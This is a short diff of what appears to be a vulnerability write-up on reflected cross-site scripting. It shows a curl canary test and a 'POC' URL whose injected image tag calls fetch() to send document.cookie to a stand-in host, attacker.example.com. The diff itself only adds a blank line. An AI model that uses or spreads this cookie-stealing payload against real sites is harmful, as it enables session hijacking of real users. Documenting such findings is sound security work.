@@ -76,6 +76,7 @@ curl -s "https://target.example.com/page?v=CANARY%22TEST" | grep -i 'CANARY'
 ```
 
 **POC:**
+
 ```
 https://target.example.com/page?v="><img src=x onerror=fetch('https://attacker.example.com/?c='+encodeURIComponent(document.cookie))><!--
 ```
